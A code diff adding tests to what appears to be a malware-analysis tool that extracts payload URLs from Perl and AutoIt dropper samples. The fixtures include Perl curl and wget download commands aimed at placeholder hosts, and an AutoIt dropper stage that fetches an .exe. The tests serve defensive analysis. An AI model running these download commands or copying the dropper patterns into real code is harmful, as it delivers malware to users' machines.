@@ -76,3 +76,23 @@ def test_samples_shell_and_python_carry_their_payload() -> None:
         assert any(bytes(x.data).startswith(b"\x7fELF") for x in s.stages if isinstance(x.data, (bytes, bytearray)))
     finally:
         argv.PARENTS.reset(tok)
+
+
+def test_perl_array_elements_and_sample() -> None:
+    s = dyn_eval.resolve_lang('my @l = ("a", "http://cdn-update.example.net/r");\nsystem("curl " . $l[1]);\n'
+                              'system("wget $l[1]");\n', "Perl")
+    assert _urls(s).count("http://cdn-update.example.net/r") == 2
+    s = dyn_eval.resolve_lang(_ms().perl_parent_array_pl().decode(), "Perl")
+    assert _urls(s) == ["https://billing-portal.example/inv/pl-array.sh",
+                        "https://billing-portal.example/inv/pl-array-2.bin"]
+
+
+def test_autoit_sample_stage_reads_the_dropper() -> None:
+    src = _ms().au3_parent_args_au3().decode()
+    (st,) = au3_eval.resolve(src).stages
+    code = st.data.decode() if isinstance(st.data, (bytes, bytearray)) else str(st.data)
+    tok = argv.PARENTS.set((("factura.au3", src),))
+    try:
+        assert _urls(au3_eval.resolve(code)) == ["http://factura-sync.example.net/f0187/visor.exe"]
+    finally:
+        argv.PARENTS.reset(tok)
